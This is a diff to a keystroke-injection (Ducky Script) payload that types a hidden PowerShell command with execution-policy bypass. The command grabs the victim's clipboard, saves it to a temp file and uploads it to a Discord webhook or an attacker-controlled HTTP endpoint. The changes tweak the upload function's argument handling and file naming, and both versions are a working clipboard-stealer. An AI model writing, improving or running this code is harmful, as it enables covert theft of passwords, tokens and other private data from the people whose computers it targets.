@@ -5,11 +5,12 @@ DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
 STRING  System.Windows.Forms|Out-Null;$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};functi
 STRING on
-STRING  UD($f,$nm){if(!(Test-Path $f)){return};if($sg.s -eq
+STRING  UD{if(!(Test-Path $args[0])){return};$f=$args[0];$nm=$args[1];if($sg.s -eq
 STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
-STRING 59-1');if(!$nm){$nm=[IO.Path]::GetFileName($f)};$nm=$nm+[guid]::NewGuid().ToString().Substring(
-STRING 0,4)+[IO.Path]::GetExtension($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposition
-STRING :
+STRING 59-1');if(!$nm){$nm=Split-Path
+STRING  $f -Leaf};$nm=($nm -replace
+STRING  '\.[a-z0-9]{2,5}$','')+'_'+[guid]::NewGuid().ToString().Substring(0,4)+[IO.Path]::GetExtension
+STRING ($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposition:
 STRING  form-data; name=`"files[0]`"; filename=`"$nm`"`r`nContent-Type:
 STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
@@ -17,5 +18,5 @@ STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBy
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};;$c=[Windows.Forms.Clipboard]::G
 STRING etText();$c|Out-File
-STRING  $env:TEMP\cb.txt -Encoding utf8;UD ($env:TEMP+'\cb.txt','clipboard')"
+STRING  $env:TEMP\cb.txt -Encoding utf8;UD ($env:TEMP+'\cb.txt') 'clipboard'"
 ENTER
